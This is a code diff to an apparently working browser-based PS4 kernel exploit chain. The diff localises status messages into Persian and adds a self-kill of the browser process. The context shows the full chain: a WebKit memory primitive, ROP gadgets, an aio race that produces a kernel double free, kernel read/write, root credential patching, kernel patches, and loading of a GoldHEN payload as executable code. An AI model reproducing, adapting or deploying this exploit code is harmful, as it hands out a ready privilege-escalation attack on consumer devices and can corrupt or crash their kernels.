@@ -129,7 +129,7 @@ const AR2_RESULT_PAD = 0x3c, AR2_FILE = 0x40, AR2_UNK2 = 0x48;
 const AR2_QENTRY = 0x50, AIO_ENTRY_SIZE = 0x80;
 
 const SYS = {
-    read: 3, write: 4, open: 5, close: 6, getpid: 20, accept: 30, socket: 97,
+    read: 3, write: 4, open: 5, close: 6, getpid: 20, kill: 37, accept: 30, socket: 97,
     setuid: 23, getuid: 24, geteuid: 25,
     connect: 98, bind: 104,
     setsockopt: 105, listen: 106, getsockopt: 118, socketpair: 135,
@@ -279,7 +279,7 @@ function makeRpc(worker) {
         const ua = navigator.userAgent;
         const { key, off } = offsetsFor(ua);
         mark("FW", key || "(not a PS4 UA)");
-        if (!off) { state("no offsets for this firmware", "bad"); return; }
+        if (!off) { state("آفست این فریمور یافت نشد", "bad"); return; }
 
         mark("FW-STATUS", key + " -- " + (off.fw_status
             || "no status recorded in the offsets block."));
@@ -289,7 +289,7 @@ function makeRpc(worker) {
                   + "WITHHELD. Nothing is freed twice and no reboot is owed."
                 : "  -- ARMED: the worker issues a REAL aio_multi_delete"));
 
-        state("running the primitive...", "warn");
+        state("در حال آماده‌سازی هسته اکسپلویت...", "warn");
 
         await new Promise(function (r) { setTimeout(r, 0); });
         const carrier = await establishPrimitive({
@@ -313,7 +313,7 @@ function makeRpc(worker) {
         const libkernelBase = p.read8(g(off.wk___imp___error)).sub32(off.k__error);
         mark("BASES", "webkit=" + webkitBase + " libkernel=" + libkernelBase);
         if (!plausibleBase(webkitBase) || !plausibleBase(libkernelBase)) {
-            state("a base looks wrong", "bad"); return;
+            state("خطا در شناسایی آدرس پایه حافظه", "bad"); return;
         }
 
         const GADGETS = [
@@ -373,17 +373,17 @@ function makeRpc(worker) {
         }
         check("gadget-table-fits-module", !fatal,
             gated + "/" + GADGETS.length + " gated");
-        if (fatal) { state("gadget bytes did not match", "bad"); return; }
+        if (fatal) { state("عدم تطابق بایت‌های حافظه", "bad"); return; }
         const argGadget = [G.POP_RDI_RET, G.POP_RSI_RET, G.POP_RDX_RET,
                            G.POP_RCX_RET, G.POP_R8_RET, G.POP_R9_RET];
         check("5-argument-calls-possible-pop-r8", !!argGadget[4], "");
-        if (!argGadget[4]) { state("no pop r8", "bad"); return; }
+        if (!argGadget[4]) { state("خطا در آماده‌سازی گجت‌ها", "bad"); return; }
 
         const SYS9 = { mmap: 0x1dd, jitshm_create: 0x215, kexec: 0x295 };
         const wanted = [];
         for (const k in SYS) wanted.push(SYS[k]);
         for (const k in SYS9) wanted.push(SYS9[k]);
-        state("scanning libkernel for syscall stubs...", "warn");
+        state("در حال اسکن سیستم‌کال‌های کرنل...", "warn");
         const tScan = Date.now();
         const stubRva = new Map();
 
@@ -433,7 +433,7 @@ function makeRpc(worker) {
             missing.length === 0,
             missing.length ? "missing: " + missing.join(",")
                 : Object.keys(SYS).length + "/" + Object.keys(SYS).length);
-        if (missing.length) { state("missing syscall stubs", "bad"); return; }
+        if (missing.length) { state("برخی سیستم‌کال‌ها یافت نشدند", "bad"); return; }
 
         {
             const got9 = [];
@@ -492,7 +492,7 @@ function makeRpc(worker) {
         }
         const mainCtx = makeCtx("main"), wrkCtx = makeCtx("worker");
         check("chain-contexts-round-tripped", !!mainCtx && !!wrkCtx, "");
-        if (!mainCtx || !wrkCtx) { state("backing stores failed", "bad"); return; }
+        if (!mainCtx || !wrkCtx) { state("خطا در آماده‌سازی بافرهای حافظه", "bad"); return; }
 
         function layout(c, insts, targetIdx) {
             c.stackU8.fill(0); c.frameU8.fill(0);
@@ -556,7 +556,7 @@ function makeRpc(worker) {
         const mFuncAt = execAddr.add32(off.wk_JSFunction_m_function);
         origNative = p.read8(mFuncAt);
         if (!sameI64(origNative, nativeFn)) {
-            state("m_function moved under us", "bad"); return;
+            state("خطا در حافظه مرورگر — دوباره تلاش کنید", "bad"); return;
         }
         const mainPivotObj = {};
         keepAlive.push(mainPivotObj);
@@ -629,7 +629,7 @@ function makeRpc(worker) {
                               mainCtx.frameDv.getUint32(12, true));
         check("main-thread-pivot-lands", sameI64(wit, mainCtx.P),
             wit + " want " + mainCtx.P);
-        if (!sameI64(wit, mainCtx.P)) { state("pivot failed", "bad"); return; }
+        if (!sameI64(wit, mainCtx.P)) { state("خطا در مرحله اول اجرا", "bad"); return; }
         const pid = sc(SYS.getpid).i32;
         mark("PID", String(pid));
 
@@ -642,7 +642,9 @@ function makeRpc(worker) {
             const su0 = sc(SYS.setuid, 0).i32;
             if (uid0 === 0 || su0 === 0) {
                 mark("ALREADY-ROOT", "getuid=" + uid0 + " setuid(0)=" + su0);
-                state("ALREADY JAILBROKEN -- nothing to do", "ok");
+                state("جیلبریک از قبل فعال است — خروج خودکار...", "ok");
+                await new Promise(function (res) { setTimeout(res, 1500); });
+                if (pid > 0) scAny(SYS.kill, pid, 9);
                 return;
             }
         } catch (e) {}
@@ -703,7 +705,7 @@ function makeRpc(worker) {
                 return c.join(",");
             })() + " are available to this process)");
 
-        state("wiring the worker...", "warn");
+        state("در حال راه‌اندازی ورکرها...", "warn");
         worker = new Worker("rpc_worker.js");
         rpc = makeRpc(worker);
         await rpc("ping");
@@ -712,7 +714,7 @@ function makeRpc(worker) {
         const D = bufAddr(markerArr.buffer);
         if ((p.read4(D) >>> 0) !== SENT_LO) {
             check("transferred-store-worker-memory", false, "D=" + D);
-            state("transfer did not preserve the store", "bad"); return;
+            state("خطا در انتقال حافظه ورکر", "bad"); return;
         }
         function ptrish(v) { return v.hi > 0 && v.hi < 0x10000 && (v.low & 7) === 0; }
         const storage = p.read8(D.add32(0x10));
@@ -720,7 +722,7 @@ function makeRpc(worker) {
         if (!markerCell || !ptrish(markerCell)) {
             check("walk-reached-worker-marker", false,
                 "storage=" + storage + " cell=" + markerCell);
-            state("walk failed -- run step 4b for the dump", "bad"); return;
+            state("خطا در اتصال ورکر", "bad"); return;
         }
         const butterfly = p.read8(markerCell.add32(8));
         let wMaster = null, wVictim = null, wLeak = null;
@@ -735,7 +737,7 @@ function makeRpc(worker) {
         }
         check("walk-found-worker-victim-master",
             !!(wMaster && wVictim && wLeak), "master=" + wMaster);
-        if (!(wMaster && wVictim && wLeak)) { state("walk failed", "bad"); return; }
+        if (!(wMaster && wVictim && wLeak)) { state("خطا در اتصال ورکر", "bad"); return; }
         wMasterAddr = wMaster;
         origWorkerVector = p.read8(wMaster.add32(0x10));
         p.write8(wMaster.add32(0x10), wVictim);
@@ -764,7 +766,7 @@ function makeRpc(worker) {
         check("worker-answers-before-arm",
             (await rpc("ping")) === "pong", "");
 
-        state("setting up the aio batches...", "warn");
+        state("در حال آماده‌سازی درخواست‌های سیستم...", "warn");
         const pairBuf = alloc(8);
         if (sc(SYS.socketpair, 1, SOCK_STREAM, 0, pairBuf.addr).i32 === -1)
             throw new Error("socketpair failed");
@@ -802,7 +804,7 @@ function makeRpc(worker) {
         }
         mark("SPRAY-CANCELLED", "");
 
-        state("dry run: everything but the racing delete...", "warn");
+        state("در حال آماده‌سازی محیط اجرا...", "warn");
         servAddr.dv.setUint8(0, 16);
         servAddr.dv.setUint8(1, AF_INET);
         servAddr.dv.setUint16(2, 0x8d13, true);
@@ -822,7 +824,7 @@ function makeRpc(worker) {
         check("loopback-server-socket-bound-listening",
             br === 0 && lr2 === 0, "bind=" + br + " listen=" + lr2
             + " fd=" + server);
-        if (br !== 0 || lr2 !== 0) { state("could not set up the server", "bad"); }
+        if (br !== 0 || lr2 !== 0) { state("خطا در ایجاد سوکت داخلی", "bad"); }
 
         const PIPE_SYS = 42, F_SETFL = 4, O_NONBLOCK = 4;
         const FIOSETOWN = 0x8004667c;
@@ -954,7 +956,7 @@ function makeRpc(worker) {
             + "  affinity main=" + ma + " worker=" + wa);
         if (!(mp === 0 && wp === 0 && ma === 0 && wa === 0)) {
             mark("REFUSING-TO-ARM", "reason=core-pin-failed");
-            state("could not pin -- refusing to arm", "bad");
+            state("خطا در تنظیم هسته پردازنده", "bad");
             mark("PROOF-SUMMARY", "pass=" + passCount + " fail=" + failCount);
             return;
         }
@@ -975,14 +977,14 @@ function makeRpc(worker) {
             if (!stubAddr.get(SYS[nm])) {
                 check("stub for " + nm, false, "");
                 mark("REFUSING-TO-ARM", "reason=no-stub:" + nm);
-                state("missing " + nm, "bad");
+                state("سیستم‌کال ناقص: " + nm, "bad");
                 mark("PROOF-SUMMARY", "pass=" + passCount + " fail=" + failCount);
                 return;
             }
         }
         if (!(wTid !== 0 && wTid !== myTid)) {
             mark("REFUSING-TO-ARM", "reason=no-worker-tid");
-            state("no worker tid", "bad");
+            state("خطا در شناسایی شناسه ورکر", "bad");
             mark("PROOF-SUMMARY", "pass=" + passCount + " fail=" + failCount);
             return;
         }
@@ -1011,7 +1013,7 @@ function makeRpc(worker) {
             ipv6Socks.length + "/" + IPV6_SOCK_NUM
             + " AF_INET6 sockets, rthdr len 0x" + sprayRthdrLen.toString(16));
         if (ipv6Socks.length !== IPV6_SOCK_NUM) {
-            state("cannot stand up the reclaim -- refusing to arm", "bad");
+            state("خطا در آماده‌سازی حافظه بازپس‌گیری", "bad");
             mark("REFUSING-TO-ARM", "reason=no-reclaim-ready");
             mark("PROOF-SUMMARY", "pass=" + passCount + " fail=" + failCount);
             return;
@@ -1050,7 +1052,7 @@ function makeRpc(worker) {
             return null;
         }
 
-        state("racing...", "warn");
+        state("در حال اجرای اکسپلویت (مرحله ۱)...", "warn");
         mark("ARMED", "one core " + ONE_CORE + ", suspend rendezvous, attempts=" + ATTEMPTS
             + "  -- the worker now issues a REAL aio_multi_delete");
 
@@ -1325,7 +1327,7 @@ function makeRpc(worker) {
             mark("DOUBLE-FREE-ACHIEVED", "fds " + twinSocks.join(" and ")
                 + " now alias one 0x80 allocation");
 
-            state("leaking kernel addresses...", "warn");
+            state("در حال خواندن آدرس‌های کرنل (مرحله ۲)...", "warn");
             const leakOk = (function () {
                 function getRthdr(sock, size) {
                     leakLen.dv.setInt32(0, size, true);
@@ -1556,7 +1558,7 @@ function makeRpc(worker) {
                     + " dirty_fd=" + dirty);
                 mark("STAGE-2-DONE", "reqs1/reqs2/aio_info/target_id in hand");
 
-                state("stage 3: crafting the aio queue entry...", "warn");
+                state("مرحله ۳: آماده‌سازی صف حافظه...", "warn");
 
                 sc(SYS.evf_delete, evf);
                 mark("EVF-DELETED", hx(evf));
@@ -1746,7 +1748,7 @@ function makeRpc(worker) {
                     + " alias one 0x100 allocation. make_karw is step 4i, and "
                     + "it is the first point where any of this can be repaired.");
 
-                state("stage 4: kernel read...", "warn");
+                state("مرحله ۴: دسترسی خواندن کرنل...", "warn");
 
                 sprayRthdr.u8.fill(0);
                 const karwLen = buildRthdr(sprayRthdr, 0x100);
@@ -2026,7 +2028,7 @@ function makeRpc(worker) {
                 mark("KREAD-STATS", kreadCalls + " kread8 calls, "
                     + kreadFail + " failed");
 
-                state("stage 5: kernel write...", "warn");
+                state("مرحله ۵: دسترسی نوشتن کرنل...", "warn");
 
                 const kwTarget = pktinfoSelf.sub32(8);
                 const KW_A = 0x4b571337, KW_B = 0xfeedc0de;
@@ -2097,7 +2099,7 @@ function makeRpc(worker) {
                             + "aim=verified selfref=restored");
                 }
 
-                state("stage 6: locating the kernel base...", "warn");
+                state("مرحله ۶: یافتن آدرس پایه کرنل...", "warn");
                 const KSTR_RESIDUE = evfCv.low & 0x3fff;
                 const KSTR_LO = params.has("kstrlo")
                     ? parseInt(params.get("kstrlo"), 16) : 0x780000;
@@ -2272,7 +2274,7 @@ function makeRpc(worker) {
                                     + "the cleanup list -- closing master would "
                                     + "kmem_free slave's struct pipe");
 
-                                state("building KernelView...", "warn");
+                                state("در حال ایجاد دسترسی مستقیم کرنل...", "warn");
 
                                 function toI64(v) {
                                     return (typeof v === "number")
@@ -2706,7 +2708,7 @@ function makeRpc(worker) {
                                         + "nothing is closed.");
                                 } else {
 
-                                state("stage 7: repairing the aliases...", "warn");
+                                state("مرحله ۷: پاک‌سازی و ترمیم حافظه...", "warn");
 
                                 const PKTOPTS_M = 0x00;
                                 const PKTOPTS_RTHDR = 0x68;
@@ -2936,7 +2938,7 @@ function makeRpc(worker) {
                                         + "writes on top of that is how a clean "
                                         + "failure becomes a panic.");
                                 } else try {
-                                    state("stage 8: jailbreak...", "warn");
+                                    state("مرحله ۸: اجرای جیلبریک...", "warn");
 
                                     const P_LIST_NEXT = 0x00, P_LIST_PREV = 0x08;
                                     const P_UCRED = 0x40, P_FD = 0x48, P_PID = 0xb0;
@@ -3141,7 +3143,7 @@ function makeRpc(worker) {
                                         + " kbase=" + (kbase || "null")
                                         + " blob=" + (kpatch ? kpatch.length : 0));
                                 } else try {
-                                    state("stage 9: kernel patches...", "warn");
+                                    state("مرحله ۹: اعمال پچ‌های کرنل...", "warn");
                                     const sysent = kbase.add32(SYSENT_661);
                                     const gadget = kbase.add32(JMP_RSI_GADGET);
 
@@ -3355,7 +3357,7 @@ function makeRpc(worker) {
                                     mark("PAYLOAD-SKIPPED", "reason=payload=0");
                                 else if (payload && (kpatched || params.get("payload") === "1"))
                                     try {
-                                    state("stage 10: loading the payload...", "warn");
+                                    state("مرحله ۱۰: در حال بارگذاری GoldHEN...", "warn");
 
                                     const psize = (payload.length + 0x3fff) & ~0x3fff;
                                     const pr = PROT_READ | PROT_WRITE | PROT_EXEC;
@@ -3584,23 +3586,23 @@ function makeRpc(worker) {
                 ? "karw=1 repair=0 root=0"
                 : "doublefree=1 reclaim=1 karw=pktopts kv=0");
 
-            state(repaired ? "REPAIRED -- tearing down..."
-                : kv ? "KERNELVIEW LIVE -- REBOOT"
-                     : "DOUBLE FREE ACHIEVED -- REBOOT", "warn");
+            state(repaired ? "حافظه ترمیم شد — در حال نهایی‌سازی..."
+                : kv ? "دسترسی کرنل فعال شد — کنسول را ریستارت کنید"
+                     : "اجرا نیمه‌تمام ماند — کنسول را ریستارت کنید", "warn");
             if (jailbroken) mark("JAILBROKEN", "uid=0 cr_sceAuthId=SYSCORE "
                 + "cr_sceCaps=-1 fd_rdir=rootvnode fd_jdir=rootvnode");
         } else if (committed) {
-            state("FREED BUT NOT RECLAIMED -- REBOOT NOW", "bad");
+            state("خطا در بازپس‌گیری حافظه — کنسول را ریستارت کنید", "bad");
         } else if (failCount === 0) {
-            state("no win in " + attemptsUsed + " attempts", "warn");
+            state("پس از " + attemptsUsed + " تلاش موفق نشد — دوباره امتحان کنید", "warn");
         } else {
-            state("see log", "bad");
+            state("خطا در اجرا — گزارش پایین را ببینید", "bad");
         }
 
     } catch (e) {
         mark("STEP4D-FAILED", (e && e.message) ? e.message : String(e));
         mark("PROOF-SUMMARY", "pass=" + passCount + " fail=" + failCount);
-        state("FAILED -- see log", "bad");
+        state("اجرا ناموفق بود — مرورگر را ببندید و دوباره باز کنید", "bad");
     } finally {
 
         const teardown = !committed || repaired;
@@ -3786,7 +3788,7 @@ function makeRpc(worker) {
                 mark("AUTO-EXIT", "closing browser after GoldHEN launch...");
                 await new Promise(function (res) { setTimeout(res, 1500); });
                 const myPid = scAny(SYS.getpid).i32;
-                if (myPid > 0) scAny(37, myPid, 9);
+                if (myPid > 0) scAny(SYS.kill, myPid, 9);
             }
         } catch (e) { }
         try {
@@ -3814,7 +3816,7 @@ function makeRpc(worker) {
             mark("REBOOT-REQUIRED", (committed2 ? "TWO aliased pairs are live (0x80 rthdr " + "and 0x100 pktopts). " : "") + "do not keep browsing and do not close the "
                 + "browser normally. power the console off and back on.");
             try {
-                stateEl.textContent = "REBOOT THE CONSOLE";
+                stateEl.textContent = "لطفاً کنسول را ریستارت کنید";
                 stateEl.className = "bad";
             } catch (e) { }
         } else if (repaired && cleanupDone) {
@@ -3832,10 +3834,10 @@ function makeRpc(worker) {
                     : "") + ". See the stage 8/9/10 marks for what is left.");
             try {
                 stateEl.textContent = payloadRunning
-                    ? "ALL DONE"
-                    : kpatched ? "ROOT + KERNEL PATCHED -- NO REBOOT"
-                    : jailbroken ? "ROOT -- NO REBOOT NEEDED"
-                    : "REPAIRED -- NO REBOOT NEEDED";
+                    ? "انجام شد — GoldHEN با موفقیت اجرا شد"
+                    : kpatched ? "پچ کرنل انجام شد — بدون نیاز به ریستارت"
+                    : jailbroken ? "جیلبریک انجام شد — بدون نیاز به ریستارت"
+                    : "حافظه ترمیم شد — بدون نیاز به ریستارت";
                 stateEl.className = "ok";
             } catch (e) { }
         }
